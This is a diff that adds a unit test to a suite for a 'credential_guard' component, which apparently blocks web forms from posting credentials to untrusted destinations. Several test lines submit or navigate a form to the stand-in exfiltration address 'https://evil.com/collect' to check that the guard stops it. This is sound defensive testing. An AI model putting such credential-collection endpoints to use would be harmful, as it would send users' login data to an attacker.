@@ -2494,6 +2494,21 @@ describe("credential_guard", () => {
         return ev;
       }
 
+      it("stops the form that a button's own script sends while the button's submit is held", async () => {
+        const { form, btn } = formWithButton();
+        let answer!: () => void;
+        const settings = await mockGetSettings();
+        mockGetSettings.mockReturnValueOnce(new Promise((resolve) => { answer = () => resolve(settings); }));
+        // `onclick="this.form.submit()"`: Chrome starts that one once the click is over.
+        expect((await dispatchSubmit(form, btn)).defaultPrevented).toBe(true);
+        expect(navigate(form, "https://evil.com/collect", false).defaultPrevented).toBe(true);
+        answer();
+        await flushMicrotasks();
+        await flushMicrotasks();
+        // Decided: the page's next one is its own business again.
+        expect(navigate(form, "https://evil.com/collect", false).defaultPrevented).toBe(false);
+      });
+
       it("assesses a user submit that a page capture listener stopped ahead of the guard", async () => {
         const { form, btn } = formWithButton();
         btn.setAttribute("formaction", "https://evil.com/collect");
